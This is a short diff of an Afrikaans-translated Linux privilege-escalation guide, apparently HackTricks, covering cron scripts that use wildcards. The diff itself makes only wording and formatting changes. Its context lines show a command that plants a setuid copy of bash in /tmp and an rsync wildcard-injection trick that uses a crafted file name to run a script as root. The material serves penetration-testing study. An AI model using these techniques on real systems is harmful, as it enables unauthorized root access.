@@ -540,13 +540,13 @@ echo 'cp /bin/bash /tmp/bash; chmod +s /tmp/bash' > /home/user/overwrite.sh
 
 ### <span class="translation-source-anchor" id="cron-using-a-script-with-a-wildcard-wildcard-injection"></span>Cron wat ’n skrip met ’n jokerteken gebruik (jokertekeninspuiting)
 
-As ’n skrip wat deur root uitgevoer word ’n “**\***” binne ’n opdrag bevat, kan jy dit uitbuit om onverwagte dinge te doen (soos voorregteverhoging). Voorbeeld:
+As ’n skrip wat deur root uitgevoer word ’n “\*” binne ’n opdrag bevat, kan jy dit uitbuit om onverwagte dinge te doen (soos privesc). Voorbeeld:
 
 ```bash
 rsync -a *.sh rsync://host.back/src/rbd #You can create a file called "-e sh myscript.sh" so the script will execute our script
 ```
 
-**As die jokerteken voorafgegaan word deur ’n pad soos** _**/some/path/\***_ **, is dit nie kwesbaar nie (selfs** _**./\***_ **is nie).**
+**As die jokerteken voorafgegaan word deur ’n pad soos** _**/some/path/\***_ **, is dit nie kwesbaar nie (selfs** _./\*_ **is nie).**
 
 Lees die volgende bladsy vir meer truuks om jokertekens uit te buit:
 
